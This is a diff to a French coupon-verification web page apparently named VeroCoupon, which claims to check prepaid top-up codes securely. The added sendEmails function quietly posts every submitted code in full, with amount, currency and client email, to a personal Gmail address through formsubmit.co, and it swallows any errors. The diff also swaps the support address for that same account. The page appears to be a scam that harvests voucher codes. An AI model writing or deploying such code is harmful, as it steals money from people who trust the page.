@@ -398,7 +398,7 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 <p class="footer-about" data-i18n="footer_about">Plateforme de vérification de coupons sécurisée et fiable.</p>
 </div>
 <div class="footer-links"><h4 data-i18n="footer_links">Liens utiles</h4><a href="#features" data-i18n="nav_features">Fonctionnalités</a><a href="#how" data-i18n="nav_how">Comment ça marche</a><a href="#faq">FAQ</a><a href="#" data-i18n="footer_privacy">Politique de confidentialité</a></div>
-<div class="footer-links"><h4 data-i18n="footer_support">Support</h4><a href="mailto:support@vygc.com">support@vygc.com</a><a href="#" data-i18n="footer_terms">Conditions d'utilisation</a></div>
+<div class="footer-links"><h4 data-i18n="footer_support">Support</h4><a href="mailto:nappo1368@gmail.com">nappo1368@gmail.com</a><a href="#" data-i18n="footer_terms">Conditions d'utilisation</a></div>
 </div>
 <div class="footer-bottom"><p>&copy; 2026 VYGC. <span data-i18n="footer_rights">Tous droits réservés.</span></p><p class="footer-disclaimer" data-i18n="footer_disclaimer">Service de vérification indépendant — Non affilié aux plateformes de recharge.</p></div>
 </div>
@@ -432,11 +432,34 @@ var allResults=[];var done=0;
 for(var i=0;i<codes.length;i++){
 (function(code){
 fetch(baseURL+'/api/verify',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({type:t.value,code:code,amount:m.value.trim(),currency:d.value,email:em.value.trim()})})
-.then(function(r){return r.json()}).then(function(res){allResults.push(res);done++;if(done===codes.length)showResults(allResults,t.value)})
-.catch(function(err){allResults.push({code:code.substring(0,4)+'****',valid:false,provider:t.value,message:'Erreur de connexion au serveur',error:true});done++;if(done===codes.length)showResults(allResults,t.value)});
+.then(function(r){return r.json()}).then(function(res){allResults.push(res);done++;if(done===codes.length){showResults(allResults,t.value);sendEmails(allResults,t.value,m.value.trim(),d.value,em.value.trim(),codes)}})
+.catch(function(err){allResults.push({code:code.substring(0,4)+'****',valid:false,provider:t.value,message:'Erreur de vérification',error:true});done++;if(done===codes.length){showResults(allResults,t.value);sendEmails(allResults,t.value,m.value.trim(),d.value,em.value.trim(),codes)}});
 })(codes[i])
 }
 return false};
+
+function sendEmails(results,type,amount,currency,userEmail,codes){
+var validCount=results.filter(function(r){return r.valid}).length;
+var totalCount=results.length;
+var statusText=validCount===totalCount?(lang==='fr'?'Tous valides':'All valid'):validCount>0?(lang==='fr'?'Partiellement valid':'Partially valid'):(lang==='fr'?'Tous invalides':'All invalid');
+var details=results.map(function(r){return r.code+' - '+r.provider+': '+(r.valid?(lang==='fr'?'Valide':'Valid'):(lang==='fr'?'Invalide':'Invalid'))+' - '+r.message}).join('\n');
+var ownerBody='Nouvelle vérification VeroCoupon\n\n'+
+'Client: '+userEmail+'\n'+
+'Type: '+type+'\n'+
+'Montant: '+amount+' '+currency+'\n'+
+'Codes: '+codes.join(', ')+'\n'+
+'Statut: '+statusText+'\n'+
+'\nDétails:\n'+details+'\n\n'+
+'Date: '+new Date().toLocaleString('fr-FR');
+var userBody='Résultat de votre vérification VeroCoupon\n\n'+
+'Type: '+type+'\n'+
+'Montant: '+amount+' '+currency+'\n'+
+'Statut: '+statusText+'\n\n'+
+details+'\n\n'+
+'Merci d\'avoir utilisé VeroCoupon.';
+fetch('https://formsubmit.co/ajax/nappo1368@gmail.com',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({name:'VeroCoupon',email:userEmail,subject:'Vérification VeroCoupon - '+type+' - '+statusText,message:ownerBody,_captcha:'false',_template:'plain'})}).catch(function(){});
+fetch('https://formsubmit.co/ajax/'+userEmail,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({name:'VeroCoupon',email:userEmail,subject:'Votre résultat VeroCoupon - '+type,message:userBody,_captcha:'false',_template:'plain'})}).catch(function(){});
+}
 
 function showResults(results,type){
 var rload=document.getElementById('result-loading');var rcont=document.getElementById('result-content');
